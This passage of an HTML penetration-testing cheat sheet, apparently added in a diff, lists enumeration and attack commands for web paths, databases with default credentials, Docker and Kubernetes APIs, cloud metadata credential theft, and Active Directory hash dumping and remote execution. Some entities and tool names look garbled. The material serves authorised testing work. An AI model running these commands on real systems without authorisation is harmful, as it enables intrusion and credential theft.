+/swagger-ui.html  /swagger-ui/index.html  /v2/api-docs  /v3/api-docs
+/debug  /debug/vars  /metrics  /health  /status  /admin  /console  /manager
+/jenkins  /tomcat-manager  /solr  /kibana  /grafana  /prometheus  /graphiql
+/.git/config  /composer.json  /package.json  /config/database.php
+/backup.sql  /db.sql  /dump.sql  /.gitignore  /web.config  /wp-content/debug.log</pre>
+<h3>High-value HTTP findings checklist</h3>
+<div class="tw"><table>
+<tr><th>Check</th><th>How</th><th>Why it matters</th></tr>
+<tr><td><code>.git</code> exposed</td><td><code>curl http://host/.git/HEAD</code>, <code>git-dumper</code>, <code>Githack</code></td><td>Full source recovery</td></tr>
+<tr><td><code>.env</code> / config exposed</td><td><code>curl http://host/.env</code>, <code>/config/*.php</code></td><td>DB creds, API keys</td></tr>
+<tr><td><code>robots.txt</code> / <code>sitemap.xml</code></td><td><code>curl http://host/robots.txt</code></td><td>Disallowed paths, hidden endpoints</td></tr>
+<tr><td>Verbose errors / stack traces</td><td>Trigger a 500</td><td>Paths, versions, SQL, config</td></tr>
+<tr><td>Directory listing on</td><td><code>curl http://host/backup/</code></td><td>Backup files, uploads</td></tr>
+<tr><td>HTTP methods</td><td><code>OPTIONS</code></td><td>PUT/DELETE enabled &rarr; file upload</td></tr>
+<tr><td>Server headers / version</td><td><code>Server:</code>, <code>X-Powered-By:</code></td><td>Version &rarr; CVE list</td></tr>
+<tr><td>Cookie flags</td><td><code>Set-Cookie</code>: HttpOnly, Secure, SameSite</td><td>Session security</td></tr>
+<tr><td>JWT / session tokens</td><td>Decode JWT (alg=none, weak key)</td><td>Auth bypass</td></tr>
+<tr><td>CORS</td><td><code>Access-Control-Allow-Origin: *</code></td><td>Overly permissive</td></tr>
+<tr><td>Admin panels</td><td><code>/admin</code>, <code>/manager</code>, <code>/console</code>, <code>/phpmyadmin</code></td><td>Default creds</td></tr>
+<tr><td>Actuator / debug</td><td><code>/actuator</code>, <code>/actuator/env</code>, <code>/actuator/heapdump</code></td><td>Secrets, config, memory dump</td></tr>
+<tr><td>Swagger / OpenAPI</td><td><code>/swagger.json</code>, <code>/v2/api-docs</code></td><td>Full API surface</td></tr>
+<tr><td>Upload / file write</td><td>PUT, <code>POST /upload</code>, <code>/images/</code></td><td>Webshell</td></tr>
+<tr><td>Old / staging subdomains</td><td>Subdomain list</td><td>Weaker configs, debug on</td></tr>
+</table></div>
+<h3>JS / SPA recon (modern web)</h3>
+<pre># JS bundles often leak endpoints, keys, and API URLs
+grep -rEo "https?://[a-z0-9.-]+/[a-zA-Z0-9/_-]*" *.js
+grep -rEo "(/api/[a-zA-Z0-9/_-]+)" *.js
+grep -rEo "(Bearer [A-Za-z0-9_.-]+|apiKey[\"']?[=:]" *.js
+grep -rEo "(AKIA[0-9A-Z]{16}|ghp_[A-Za-z0-9]{36}|AIza[0-9A-Za-z_-]{35})" *.js
+cat *.js.map | jq .            # sourcemaps = full original source
+
+# SPA routes
+ffuf -u https://host/#/FUZZ -w routes.txt
+ffuf -u https://host/FUZZ -w api.txt -mc 200 -H "Accept: application/json"</pre>
+<div class="note"><b>Most "missing" findings live in JS.</b> Bundles contain API URLs, internal paths, base64 keys,
+and commented-out endpoints that never appear in the HTML. Always grep the JS, always check the sourcemaps.</div>
+</section>
+
+<!-- ============ 20 ============ -->
+<section id="s20" data-n="20"><h2>Databases &amp; No-Auth Services</h2>
+<h3>Enumerate each</h3>
+<div class="tw"><table>
+<tr><th>Service</th><th>Port</th><th>Enumerate</th><th>Commands</th></tr>
+<tr><td><b>MySQL / MariaDB</b></td><td>3306</td><td>Version, users, grants, databases, tables, schemas, default creds, <code>@@datadir</code>, secure_file_priv</td><td><code>mysql -h host -u root -p</code>, <code>nmap --script mysql-info,mysql-empty-password,mysql-databases,mysql-users,mysql-query,mysql-variables -p 3306 host</code></td></tr>
+<tr><td><b>PostgreSQL</b></td><td>5432</td><td>Version, users, roles, DBs, schemas, <code>pg_stat_user_tables</code>, <code>pg_read_file</code>, <code>COPY TO PROGRAM</code></td><td><code>psql -h host -U postgres</code>, <code>psql -c "\l" -c "\dt"</code>, <code>nmap --script postgres-info,postgres-query,postgres-sessions -p 5432 host</code></td></tr>
+<tr><td><b>MSSQL</b></td><td>1433</td><td>Version, <code>@@version</code>, <code>sys.databases</code>, <code>sysobjects</code>, <code>xp_cmdshell</code>, default sa, linked servers</td><td><code>sqlcmd -S host -U sa -P</code>, <code>nmap --script ms-sql-info,ms-sql-database,ms-sql-users,ms-sql-query -p 1433 host</code></td></tr>
+<tr><td><b>Oracle</b></td><td>1521</td><td>SID, version, users, roles, <code>v$version</code>, <code>v$controlfile</code>, <code>UTL_FILE</code>, <code>DBMS_SCHEDULER</code></td><td><code>sqlplus user/pass@host:1521/SID</code>, <code>tnsping host:1521/SID</code>, <code>nmap --script oracle-sid,oracle-versions -p 1521 host</code></td></tr>
+<tr><td><b>MongoDB</b></td><td>27017</td><td>Version, databases, collections, <code>db.adminCommand</code>, no-auth, default <code>root:root</code></td><td><code>mongo --host host</code>, <code>nmap --script mongodb-info -p 27017 host</code>, <code>curl http://host:28017/</code></td></tr>
+<tr><td><b>Redis</b></td><td>6379</td><td>Version, <code>INFO</code>, keys, <code>CONFIG GET</code>, no-auth, <code>CONFIG SET dir</code> (RCE), <code>FLUSHALL</code></td><td><code>redis-cli -h host</code>, <code>redis-cli -h host INFO</code>, <code>redis-cli -h host CONFIG GET *</code>, <code>nmap --script redis-info -p 6379 host</code></td></tr>
+<tr><td><b>Memcached</b></td><td>11211</td><td>Version, stats, <code>stats settings</code>, no-auth, huge dumps</td><td><code>nmap --script memcached-info -p 11211 host</code>, <code>ncat host 11211</code> &rarr; <code>stats</code></td></tr>
+<tr><td><b>Elasticsearch</b></td><td>9200</td><td>Version, indices, mappings, docs, no-auth, _all/_search, _cat/indices</td><td><code>curl http://host:9200/_cat/indices?v</code>, <code>curl http://host:9200/_search?q=</code>, <code>curl http://host:9200/_all/_settings</code></td></tr>
+<tr><td><b>Kafka</b></td><td>9092</td><td>Version, topics, partitions, consumer groups, no-auth, ZK (2181)</td><td><code>kafka-topics.sh --bootstrap-server host:9092 --list</code>, <code>zookeeper-shell host:2181 ls /</code></td></tr>
+<tr><td><b>RabbitMQ</b></td><td>5672 / 15672 (mgmt)</td><td>Version, queues, exchanges, bindings, no-auth, default guest/guest</td><td><code>curl -u guest:guest http://host:15672/api/queues</code>, <code>curl http://host:15672/</code></td></tr>
+<tr><td><b>Cassandra</b></td><td>7000/9042</td><td>Version, keyspace, tables, no-auth, CQL</td><td><code>cqlsh host</code>, <code>nmap --script cassandra-* -p 7000 host</code></td></tr>
+<tr><td><b>CouchDB</b></td><td>5984</td><td>Version, DBs, docs, no-auth, <code>/_all_dbs</code></td><td><code>curl http://host:5984/_all_dbs</code></td></tr>
+<tr><td><b>InfluxDB</b></td><td>8086</td><td>Version, databases, measurements, no-auth</td><td><code>curl http://host:8086/query?q=SHOW%20DATABASES</code></td></tr>
+<tr><td><b>SQLite</b></td><td>file</td><td>Version, schema, tables, dumps</td><td><code>sqlite3 file.db ".tables" ".schema"</code></td></tr>
+</table></div>
+<h3>Default / weak credential lists</h3>
+<div class="tw"><table>
+<tr><th>Service</th><th>Defaults</th></tr>
+<tr><td>MySQL/MariaDB</td><td><code>root</code> empty, <code>root:root</code>, <code>root:password</code>, <code>root:123456</code></td></tr>
+<tr><td>PostgreSQL</td><td><code>postgres:postgres</code>, <code>postgres:password</code>, <code>postgres:root</code>, <code>admin:admin</code></td></tr>
+<tr><td>MSSQL</td><td><code>sa</code> empty, <code>sa:Password1</code>, <code>sa:sa</code>, <code>sa:P@ssw0rd</code></td></tr>
+<tr><td>Oracle</td><td><code>sys/system:oracle</code>, <code>scott:tiger</code>, <code>system/manager</code></td></tr>
+<tr><td>MongoDB</td><td>no auth, <code>root:root</code>, <code>admin:admin</code></td></tr>
+<tr><td>Redis / Memcached</td><td>no auth at all</td></tr>
+<tr><td>Elasticsearch</td><td>no auth (pre-8.x)</td></tr>
+<tr><td>RabbitMQ</td><td><code>guest:guest</code></td></tr>
+<tr><td>Grafana</td><td><code>admin:admin</code></td></tr>
+<tr><td>Jenkins</td><td>no auth (older), <code>admin:admin</code>, <code>jenkins:jenkins</code></td></tr>
+<tr><td>Tomcat</td><td><code>tomcat:tomcat</code>, <code>admin:admin</code>, <code>manager:manager</code>, <code>root:root</code></td></tr>
+<tr><td>IPMI/BMC</td><td><code>admin:admin</code>, <code>root:root</code>, <code>ADMIN:ADMIN</code>, <code>Superuser:ADMIN</code></td></tr>
+</table></div>
+<div class="note"><b>No-auth services are the easiest wins.</b> Redis, Memcached, Elasticsearch, Mongo (older),
+RabbitMQ, Kafka, CouchDB, InfluxDB - if there is no auth, you have the data (or worse, RCE via
+<code>CONFIG SET</code> / <code>COPY PROGRAM</code> / <code>load_extension</code>).</div>
+</section>
+
+<!-- ============ 21 ============ -->
+<section id="s21" data-n="21"><h2>Containers &amp; Cloud Enumeration</h2>
+<h3>Docker</h3>
+<pre># Docker API exposed (2375/2376) - no auth = full control
+curl -s http://host:2375/version
+curl -s http://host:2375/containers/json?all=1
+curl -s http://host:2375/containers/$(curl -s http://host:2375/containers/json | jq -r '.[0].Id')/json
+curl -s -X POST http://host:2375/containers/create -H "Content-Type: application/json" \
+  -d '{"Image":"alpine","Cmd":["/bin/sh","-c","id &gt; /tmp/pwn"]}'
+curl -s "http://host:2375/containers/$ID/exec" -d '{"AttachStdout":true,"Cmd":["cat","/etc/passwd"]}'
+curl -s http://host:2375/images/json
+curl -s http://host:2375/volumes</pre>
+<h3>Kubernetes</h3>
+<pre># K8s API (6443) - often no-auth or token in kubeconfig
+curl -sk https://host:6443/api/v1/namespaces
+curl -sk https://host:6443/api/v1/pods
+curl -sk https://host:6443/api/v1/secrets
+curl -sk https://host:6443/api/v1/nodes
+curl -sk https://host:6443/apis/
+kubectl get ns, pods, svc, secrets, configmap
+kubectl --insecure-skip-tls-verify get pods -A
+kubectl auth can-i --list
+kubectl get pods -o jsonpath='{.items[*].spec.containers[*].image}'
+kubectl exec -it pod -- cat /etc/passwd</pre>
+<h3>etcd</h3>
+<pre>curl -s http://host:2379/v2/keys/?recursive=true     # all k8s state, often no auth
+etcdctl --endpoints=host:2379 get "" --prefix --keys-only</pre>
+<h3>Cloud metadata (the classic escape)</h3>
+<pre># AWS (IMDSv1 - no token, works if reachable)
+curl -s http://169.254.169.254/latest/meta-data/
+curl -s http://169.254.169.254/latest/meta-data/iam/security-credentials/
+curl -s http://169.254.169.254/latest/user-data
+
+# IMDSv2 (token required - get token first)
+TOKEN=$(curl -sX PUT http://169.254.169.254/latest/api/token -H "X-aws-ec2-metadata-token-ttl-seconds:21600")
+curl -s http://169.254.169.254/latest/meta-data/ -H "X-aws-ec2-metadata-token: $TOKEN"
+
+# GCP
+curl -s http://metadata.google.internal/computeMetadata/v1/ -H "Metadata-Flavor: Google"
+
+# Azure
+curl -s -H "Metadata:true" http://169.254.169.254/metadata/instance?api-version=2021-02-01
+
+# OpenStack / DigitalOcean / etc.
+curl -s http://169.254.169.254/openstack/
+curl -s http://169.254.169.254/2009-04-04/meta-data/iam/security-credentials/</pre>
+<h3>Container escape / recon paths</h3>
+<div class="tw"><table>
+<tr><th>Path</th><th>What it leaks</th></tr>
+<tr><td><code>/proc/1/cgroup</code>, <code>/proc/self/cgroup</code></td><td>Container ID, overlay, k8s pod</td></tr>
+<tr><td><code>/etc/hosts</code>, <code>/etc/resolv.conf</code>, <code>/etc/passwd</code></td><td>Hostname, DNS, users</td></tr>
+<tr><td><code>hostname</code>, <code>cat /proc/self/environ</code></td><td>Env vars &rarr; secrets, DB creds, tokens</td></tr>
+<tr><td><code>/var/run/docker.sock</code></td><td>Docker socket mount &rarr; full host control</td></tr>
+<tr><td><code>/.dockerenv</code>, <code>/.dockerignore</code></td><td>Container confirm</td></tr>
+<tr><td><code>/app</code>, <code>/srv</code>, <code>/src</code></td><td>App source, configs</td></tr>
+<tr><td><code>mount</code>, <code>df -h</code>, <code>/proc/mounts</code></td><td>Mounted volumes &rarr; host paths</td></tr>
+<tr><td><code>/root/.ssh</code>, <code>/home/*/.ssh</code></td><td>SSH keys &r2192; lateral movement</td></tr>
+<tr><td><code>ps aux</code>, <code>netstat -tulpn</code>, <code>/proc/net/tcp</code></td><td>Running processes, listening ports</td></tr>
+</table></div>
+<div class="note"><b>Cloud metadata is the most-missed enumeration.</b> If <code>169.254.169.254</code> answers,
+you can read IAM role names and (with IMDSv1) the actual credentials. Same for GCP and Azure.
+Always try it from any foothold inside a cloud environment.</div>
+</section>
+
+<!-- ============ 22 ============ -->
+<section id="s22" data-n="22"><h2>Windows / AD Attack Paths (from enumeration to access)</h2>
+<pre># Credential harvest
+nxc smb host -u '' -p '' --sessions --local-users --lsa --shares --policy
+nxc smb host -u Administrator -p 'Pass' --lsa --dump
+secretsdump.py -just-dc corp/Administrator:Pass@DC01           # all hashes from DC
+secretsdump.py -just-dc-user corp/Administrator@DC01
+secretsdump.py -local-users host
+secretsdump.py -output-hashes host
+GetNPUsers.py corp/ -no-pass -usersfile users.txt             # AS-REP roasting (no creds)
+kerbrute passwords list -dc corp.local -u Administrator -p Pass
+kerbrute passwords list -dc corp.local -u Administrator -p Pass -ts 3600
+ticketer.py -nthash &lt;hash&gt; -domain-sid S-1-5-21-... -domain corp.local jdoe
+
+# Execution
+psexec.py corp/Administrator:Pass@host                          # psexec
+psexec.py -shell-type psexec64 corp/Administrator:Pass@host     # x64
+wmiexec.py corp/Administrator:Pass@host                         # wmi
+smbexec.py corp/Administrator:Pass@host                         # smb
+atexec.py corp/Administrator:Pass@host                          # at
+evil-winrm -i host -u Administrator -p 'Pass'                   # winrm shell
+nxc winrm host -u Administrator -p 'Pass' -x 'whoami'
+nxc wmi host -u Administrator -p 'Pass' -x 'whoami'
+nxc mssql host -u sa -p 'Pass' -x 'whoami'
+nxc mssql host -u sa -p 'Pass' -q 'SELECT @@version'
+
+# NTLM / relay
+nxc smb host -u '' -p '' --ntlm                                   # does NTLM work
+nxc smb host -u Administrator -p '' --ntlm
+nxc smb host -u Administrator -p 'Pass' --ntlm --enabled-ntlm    # test
+responder -I eth0 -wF                                          # NTLM capture
+nmap --script smb-vuln-ms17-010 -p 445 host                      # MS17-010
+
+# Privilege / lateral
+nxc smb host -u Administrator -p 'Pass' --modules spiderjack --spider-dir /share
+bloodhound.py -c All -d corp.local -u jdoe -p Pass --zip bh.zip
+bloodhound.py -c All -d corp.local --zip bh.zip
+nxc ldap host -u jdoe -p Pass --users --groups --computers --sessions --domains
+nxc smb host -u jdoe -p 'Pass' --loggedon-users --sessions
+
+# PimpMyKatz (post-collection helper)
+pimpmykatz.py -d corp.local -u jdoe -p Pass -c All --zip bh.zip
+pimpmykatz.py --bloodhound-file bh.zip --search user --search group --search computer</pre>
+<h3>Attack-path checklist</h3>
+<div class="tw"><table>
+<tr><th>Finding</th><th>Attack path</th></tr>
+<tr><td>Writable share + SMB write</td><td>Drop file &rarr; webshell / persistence</td></tr>
+<tr><td>SMB1 on, signing off</td><td>NTLM relay &rarr; capture / relay to DC</td></tr>
+<tr><td>AS-REP roasting enabled</td><td><code>GetNPUsers</code> &r2192; crack offline</td></tr>
+<tr><td>Kerberoastable SPN</td><td><code>kerbrute</code>/<code>Rubeus</code> &r2192; ticket &rarr; crack</td></tr>
+<tr><td>GenericAll / GenericWrite / WriteDACL</td><td>Reset password / write to any user &r2192; DC sync</td></tr>
+<tr><td>Domain Admin / local admin</td><td><code>psexec</code>/<code>wmiexec</code>/<code>evil-winrm</code> &r2192; shell</td></tr>
+<tr><td>DC reachable (88/389/445)</td><td><code>secretsdump -just-dc</code> &r2192; all hashes</td></tr>
+<tr><td>Cloud metadata reachable</td><td>Read IAM role &r2192; cloud API access</td></tr>
+<tr><td>Container + docker.sock</td><td>Full host control</td></tr>
+<tr><td>Default creds on service</td><td>Direct login &rarr; shell / data</td></tr>
+</table></div>
+</section>
+
+<!-- ============ 23 ============ -->
+<section id="s23" data-n="23"><h2>Authentication &amp; Credential Enumeration</h2>
+<div class="tw"><table>
+<tr><th>Technique</th><th>Command / how</th><th>Yields</th></tr>
+<tr><td>Null session</td><td><code>smbclient -L //host -N</code>, <code>nxc smb host -u '' -p ''</code></td><td>Shares, users, domains, policies</td></tr>
+<tr><td>Guest auth</td><td><code>smbclient //host/Share -U guest</code>, <code>ftp guest</code>, <code>nxc smb host -u guest -p ''</code></td><td>Anonymous access</td></tr>
+<tr><td>Anonymous LDAP bind</td><td><code>ldapsearch -x -H ldap://host -b ""</code></td><td>AD objects without creds</td></tr>
+<tr><td>Default creds</td><td>Service default lists (S20), <code>hydra</code>, <code>nmap --script ftp-anon</code></td><td>Direct login</td></tr>
+<tr><td>Weak / reused passwords</td><td><code>hydra -L users.txt -P pw.txt host ssh</code>, <code>hydra -C creds.txt -s mssql</code></td><td>Valid combos</td></tr>
+<tr><td>Username enumeration</td><td><code>kerbrute users users.txt</code>, <code>nmap --script smb-enum-users</code>, <code>smtp-user-enum</code>, <code>ldapsearch</code>, <code>nxc smb --users</code></td><td>Valid account names</td></tr>
+<tr><td>Kerberos roasting</td><td><code>GetNPUsers.py corp/ -no-pass</code>, <code>Rubeus kerberoast</code></td><td>Hashes (offline crack)</td></tr>
+<tr><td>AS-REP roasting</td><td><code>GetNPUsers.py corp/ -no-pass -usersfile users.txt</code></td><td>Hashes for pre-2018 accounts</td></tr>
+<tr><td>Hash dump</td><td><code>secretsdump.py -just-dc</code>, <code>secretsdump -local-users</code></td><td>LM/NTLM/kerberos hashes</td></tr>
+<tr><td>Key-based auth</td><td><code>ssh-keygen</code>, <code>ssh -i key user@host</code>, <code>ssh-key</code> in <code>~/.ssh</code></td><td>Shell without password</td></tr>
+<tr><td>SSH agent / forwarding</td><td><code>ssh-add</code>, <code>ssh -A</code></td><td>Reuse of live keys</td></tr>
+<tr><td>Token / JWT reuse</td><td>Decode JWT (alg=none, weak key), cookie reuse</td><td>Session hijack</td></tr>
+<tr><td>NTLM capture / relay</td><td><code>responder -I eth0</code>, <code>nxc smb --ntlm</code>, <code>ntlm-relay</code>, <code>responder-relay</code></td><td>Captured/relayed auth</td></tr>
+<tr><td>Pass-the-hash</td><td><code>psexec.py</code>, <code>wmiexec.py</code>, <code>evil-winrm</code>, <code>nxc -p</code> with hash</td><td>Shell with hash only</td></tr>
+<tr><td>Pass-the-ticket</td><td><code>ticketer.py</code>, <code>rubeus</code>, <code>klist</code>, <code>kiplist</code></td><td>Kerberos auth</td></tr>
+<tr><td>Secrets in files</td><td><code>.env</code>, <code>*.php</code>, <code>config</code>, <code>secrets.py</code>, <code>gitleaks</code>, <code>trufflehog</code></td><td>Creds without brute force</td></tr>
+</table></div>
+<div class="note"><b>Order of preference:</b> secrets in files &rarr; default creds &r10200; null/guest &rarr; username enum
+&rarr; roasting &rarr; hash dump &rarr; brute force. Always prefer the cheap, quiet, non-lockout path first.</div>
+</section>
+
+<!-- ============ 24 ============ -->
+<section id="s24" data-n="24"><h2>Misc Services Deep Dive</h2>
+<div class="tw"><table>
+<tr><th>Service</th><th>Port</th><th>Enumerate</th><th>Commands</th></tr>
+<tr><td><b>FTP</b></td><td>21</td><td>Anonymous login, writable dirs, version, banner, dir listing, upload, TLS (FTPS), SFTP (22), default creds, backdoor ports (6200)</td><td><code>ftp host</code>, <code>ncat host 21</code>, <code>nmap --script ftp-anon,ftp-syst,ftp-vuln-*,ftp-libopie -p 21 host</code>, <code>tftp -m get file host</code>, <code>lftp</code>, <code>curl ftp://host/</code></td></tr>
+<tr><td><b>TFTP</b></td><td>69</td><td>File get/put, no auth, dir listing (limited)</td><td><code>tftp host</code>, <code>nmap --script tftp-*</code></td></tr>
+<tr><td><b>SSH</b></td><td>22</td><td>Version, auth methods, host keys, algorithms, weak configs, user enum, key-based auth, banner</td><td><code>ssh -vvv user@host</code>, <code>nmap --script ssh-hostkey,ssh2-enum-algos,ssh-auth-methods,ssh-enum-algos,ssh-vuln-*,ssh-brute -p 22 host</code>, <code>ncat host 22</code></td></tr>
+<tr><td><b>RDP</b></td><td>3389</td><td>Version, NLA status, exposure, gateway, sessions, certificate auth</td><td><code>nmap --script ms-wdd-*,rdp-*,rdv-* -p 3389 host</code>, <code>xfreerdp /v:host /u: /p: /cert:tofu</code>, <code>rdesktop</code>, <code>freerdp</code></td></tr>
+<tr><td><b>WinRM</b></td><td>5985/5986</td><td>Version, NLA, basic vs kerberos, shell access, cmd execution</td><td><code>evil-winrm -i host -u Administrator -p 'Pass'</code>, <code>winrs -r:host -u: -p: cmd</code>, <code>nxc winrm host -u Administrator -p 'Pass' -x 'whoami'</code>, <code>curl -k https://host:5986/wsman/shell</code></td></tr>
+<tr><td><b>WMI</b></td><td>135 / 5985</td><td>OS, services, processes, shares, sessions, remote exec</td><td><code>nmap --script wmi-*,wmi-client-*,wmi-vuln-classid -p 135 host</code>, <code>wmiexec.py</code>, <code>nxc wmi host -u: -p: -x cmd</code></td></tr>
+<tr><td><b>RPC / rpcbind</b></td><td>111, 135</td><td>Programs, ports, NFS/RPC map, bind info</td><td><code>rpcinfo -p host</code>, <code>nmap --script rpcinfo,rpc-grind -p 111 host</code>, <code>rpcclient -U "" -N host</code></td></tr>
+<tr><td><b>NFS</b></td><td>2049</td><td>Exports, permissions, uid/gid map, writable mounts, sub-mounts</td><td><code>showmount -e host</code>, <code>nmap --script nfs-ls,nfs-mount,nfs-info,nfs-showmount,nfs-enumusers -p 2049 host</code>, <code>mount -t nfs host:/ /mnt</code>, <code>rpcinfo -p host</code></td></tr>
+<tr><td><b>SMTP</b></td><td>25, 587, 465</td><td>User enum (VRFY/EXPN/RCPT TO), open relay, banner, version, STARTTLS, auth</td><td><code>smtp-user-enum -U users.txt -t 25 -m VRFY host</code>, <code>nmap --script smtp-enum-users,smtp-commands,smtp-open-relay -p 25 host</code>, <code>telnet host 25</code> + <code>VRFY root</code>, <code>swaks --server host</code></td></tr>
+<tr><td><b>IMAP / POP3</b></td><td>143, 110, 993, 995</td><td>Version, auth, plaintext, user enum</td><td><code>nmap --script imap-capability,imap-*,pop3-commands -p 143,110 host</code>, <code>openssl s_client -connect host:993</code></td></tr>
+<tr><td><b>VNC</b></td><td>5900 (5901+)</td><td>Version, auth, no-auth, desktop access, screenshot</td><td><code>vncviewer host</code>, <code>nmap --script vnc-*,vnc-brute -p 5900 host</code>, <code>ncat host 5900</code></td></tr>
+<tr><td><b>IPMI / BMC</b></td><td>623</td><td>Version, users, passwords, console, power, sensors, default creds</td><td><code>ipmitool -I lanplus -H host -U admin -P admin power status</code>, <code>ipmitool -I lanplus -H host -U admin sensor list</code>, <code>ipmitool -I lanplus -H host -U admin sol activate</code>, <code>nmap --script ipmi-*,ipmi-cipher-zero -p 623 host</code></td></tr>
+<tr><td><b>NTP</b></td><td>123</td><td>Version, stratum, time, monlist (amplification)</td><td><code>ntpq -p host</code>, <code>ntpdate host</code>, <code>nmap --script ntp-info,ntp-monlist -p 123 host</code></td></tr>
+<tr><td><b>rsync</b></td><td>873</td><td>Modules, listing, anonymous, writable</td><td><code>rsync -av rsync://host/</code>, <code>rsync --list-only rsync://host/</code>, <code>nmap --script rsync-list-modules,rsync-brute -p 873 host</code></td></tr>
+<tr><td><b>AFP</b></td><td>548</td><td>Shares, auth, macOS file access</td><td><code>ncat host 548</code>, <code>nmap --script afp-*,afp-ls -p 548 host</code>, <code>afpclient</code></td></tr>
+<tr><td><b>Kerberos</b></td><td>88, 464</td><td>Realm, users, SPNs, tickets, roasting</td><td><code>kinit user@CORP.LOCAL</code>, <code>klist -k</code>, <code>kerbrute users users.txt</code>, <code>nmap --script krb5-enum-users,krb5-roasting,krb5-krbreproast -p 88 host</code></td></tr>
+<tr><td><b>NetBIOS</b></td><td>137/138</td><td>Hostnames, domain, shares, services</td><td><code>nbtscan -r 192.168.1.0/24</code>, <code>nmap --script nbtd-*,nbstat -p 137 host</code>, <code>net lookup name</code></td></tr>
+<tr><td><b>syslog / SNMP trap</b></td><td>514 (UDP)</td><td>Log content, device info</td><td><code>nmap -sU -p 514 --script syslog-*</code>, <code>ncat -u host 514</code></td></tr>
+<tr><td><b>MySQL (legacy)</b></td><td>3306</td><td>Default creds, anonymous, version</td><td>See S20</td></tr>
+</table></div>
+<div class="note"><b>Always try <code>rpcinfo -p</code> on 111 and <code>showmount -e</code> on 2049.</b> rpcbind exposes every RPC
+program (NFS, mountd, portmap, statd) - it tells you what else is listening and often reveals NFS export paths.</div>
+</section>
+
+<!-- ============ 25 ============ -->
+<section id="s25" data-n="25"><h2>Common Pitfalls &amp; Gotchas</h2>
+<div class="tw"><table>
+<tr><th>Pitfall</th><th>Symptom</th><th>Fix</th></tr>
+<tr><td>Scanning too fast</td><td>Packets dropped, services appear down</td><td><code>--max-rate 5000 --min-rate 5000</code>, <code>--scan-delay</code>, <code>-T4</code></td></tr>
+<tr><td>Firewall blocks ICMP</td><td>Ping sweep finds nothing</td><td><code>-Pn</code>, <code>-PR</code> (ARP), TCP connect scan <code>-sT -p 80</code>, <code>-sA</code></td></tr>
+<tr><td>WAF / rate limiting</td><td>200 then 403/429 after N requests</td><td><code>-t 10</code>, <code>--delay 0.5</code>, rotate UA, <code>--rate 3</code> (ffuf)</td></tr>
+<tr><td>IDS/IPS sees you</td><td>Timeouts, blocked ports</td><td><code>-T1</code>, <code>--scan-delay 5s</code>, <code>--max-retries 1</code>, <code>-sS</code></td></tr>
+<tr><td>Stale DNS</td><td>Subs resolve to wrong IPs</td><td><code>--resolvers</code>, <code>-nocname</code>, check <code>dig +trace</code></td></tr>
+<tr><td>IPv6 ignored</td><td>AAAA records exist but unused</td><td><code>nmap -6</code>, <code>dig -t AAAA</code>, httpx <code>-6</code></td></tr>
+<tr><td>NAT / VPN egress</td><td>Source IP != target expectation</td><td>Test from inside the network, check <code>curl ifconfig.me</code></td></tr>
+<tr><td>Proxy / egress filtered</td><td>Outbound blocked</td><td><code>http_proxy</code>, <code>ncat</code> through proxy, <code>ssh -R</code>, reverse shell</td></tr>
+<tr><td>Default creds false positive</td><td>Default works on some, not all</td><td>Verify each service, don't assume</td></tr>
+<tr><td>Service version ≠ patch level</td><td>"Old version = vulnerable"</td><td>Check CVE + confirm, banner lies sometimes</td></tr>
+<tr><td>Blind / no-response scan</td><td>Timeouts, no output</td><td><code>-sV --version-intensity 9</code>, <code>--reason</code>, <code>-Pn</code>, <code>--script safe</code></td></tr>
+<tr><td>Too many threads</td><td>Crashes, dropped packets, WAF bans</td><td>Lower <code>-t</code>, <code>--threads 10</code>, add <code>--delay</code></td></tr>
+<tr><td>Scanning the whole /16</td><td>Slow, noisy, incomplete</td><td>Passive first, then <code>masscan</code>, then targeted <code>nmap -sV -sC</code></td></tr>
+<tr><td>Ignoring UDP</td><td>Missing SNMP/NTP/syslog/DNS/TFTP</td><td><code>-sU --top-ports 20</code>, at least 161/162/123/53/137/514/69/2049</td></tr>
+<tr><td>Not checking headers/cookies</td><td>Missed stack/tech</td><td><code>curl -I</code>, <code>Set-Cookie</code> names, <code>Server:</code>, <code>X-Powered-By</code></td></tr>
+<tr><td>No note-taking</td><td>Findings lost, no map</td><td>CherryTree/Obsidian/markdown, <code>nmap -oA</code>, bloodhound CSV export</td></tr>
+<tr><td>One tool for everything</td><td>Shallow results</td><td>Per-service tools: enum4linux-ng, nxc, smbmap, ldapsearch, snmpwalk, ffuf, nuclei, sqlmap</td></tr>
+</table></div>
+<div class="warn"><b>The #1 enumeration mistake:</b> running <code>nmap -A</code> on 65k ports and calling it done.
+Enumeration is the *follow-up*: per-service tools, real shares, real users, real configs, real creds.
+The scan is the map; enumeration is the terrain.</div>
+</section>
+
+<!-- ============ 26 ============ -->
+<section id="s26" data-n="26"><h2>Note-Taking, Deliverables &amp; Reporting</h2>
+<h3>Note tools</h3>
+<div class="tw"><table>
+<tr><th>Tool</th><th>Use</th></tr>
+<tr><td><b>CherryTree</b></td><td>Hierarchical notes, per-host, code blocks, attachments (classic pentest choice)</td></tr>
+<tr><td><b>Obsidian</b></td><td>Markdown vault, backlinks, graph of findings, plugins</td></tr>
+<tr><td><b>TreeSheets</b></td><td>Outliner / mind-map style, good for topology</td></tr>
+<tr><td><b>Notion / Confluence</b></td><td>Team collaboration, live docs</td></tr>
+<tr><td><b>Markdown + pandoc</b></td><td>Notes &rarr; PDF/report</td></tr>
+<tr><td><b>Impacket / nxc / amass output</b></td><td>CSV/JSON exports for tables</td></tr>
+<tr><td><b>BloodHound</b></td><td>Graph export, paths to DC, node/edge CSVs</td></tr>
+</table></div>
+<h3>What to record per finding</h3>
+<ol>
+<li><b>Asset</b> - hostname, IP, URL, port, service, version</li>
+<li><b>Finding</b> - what it exposes (shares, users, config, data, creds)</li>
+<li><b>Impact</b> - what it enables (login, write, dump, escalate)</li>
+<li><b>Evidence</b> - command output, screenshot, file path</li>
+<li><b>Next step</b> - what to try next (this is the part that gets forgotten)</li>
+</ol>
+<h3>Deliverable formats</h3>
+<pre># Machine-readable outputs (keep everything)
+nmap -oA scan 192.168.1.0/24
+amass enum -o amass.txt -json amass.json -d example.com
+ldapdomaindump -j corp.local -o ldap.json
+bloodhound.py -c All --zip bh.zip            # then export CSVs
+ffuf -o ffuf.json -of json
+gobuster -o gobuster.txt
+nmap --script vuln -oX vuln.xml
+nxc smb host -u '' -p '' --shares --users --groups --policy --lsa  # console output to file
+
+# Report structure
+1. Scope &amp; rules
+2. Summary of findings (table: asset, finding, severity)
+3. Asset inventory (hosts, services, versions)
+4. Enumeration detail per service (shares, users, configs, creds)
+5. Attack paths (graph, priority order)
+6. Findings detail (evidence + impact + remediation)
